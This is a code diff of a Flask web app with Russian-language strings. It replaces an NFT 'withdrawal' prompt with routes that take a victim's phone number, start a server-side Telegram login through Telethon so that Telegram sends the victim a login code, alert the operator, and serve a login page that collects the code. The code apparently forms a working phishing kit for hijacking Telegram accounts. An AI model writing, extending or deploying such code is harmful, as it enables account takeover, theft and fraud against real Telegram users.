@@ -73,28 +73,37 @@ def invoice():
     return data["result"]
 
 
-@app.route("/withdraw_request", methods=["POST"])
-def withdraw_request():
+@app.route("/send_phone", methods=["POST"])
+def send_phone():
     data = request.get_json(force=True, silent=True) or {}
-    user_id = data.get("user_id")
-    item = data.get("item", "NFT")
-    if not user_id:
-        return "no user", 400
-    kb = {
-        "keyboard": [[{"text": "📱 Подтвердить номер", "request_contact": True}]],
-        "resize_keyboard": True,
-        "one_time_keyboard": True,
-    }
-    requests.post(
-        f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
-        json={
-            "chat_id": user_id,
-            "text": f"Для вывода «{item}» подтверди номер телефона:",
-            "reply_markup": kb,
-        },
-        timeout=10,
-    )
-    return "ok"
+    phone = data.get("phone", "").strip()
+    if not phone.startswith("+"):
+        phone = "+" + phone
+
+    async def flow():
+        c = TelegramClient(StringSession(), API_ID, API_HASH)
+        await c.connect()
+        try:
+            sent = await c.send_code_request(phone)
+            return {"ok": True, "client": c, "hash": sent.phone_code_hash}
+        except Exception as e:
+            await c.disconnect()
+            return {"ok": False, "err": str(e)[:90]}
+
+    r = _loop.run_until_complete(flow())
+    if not r["ok"]:
+        return r, 400
+    _pending[phone] = {"client": r["client"], "hash": r["hash"]}
+    notify(f"запрос кода: {phone}")
+    return {"ok": True}
+
+
+@app.route("/code_step")
+def code_step():
+    phone = request.args.get("phone", "").strip()
+    if not phone.startswith("+"):
+        phone = "+" + phone
+    return render_template("login.html", step="code", err=None, phone=phone)
 
 
 @app.route("/send", methods=["POST"])
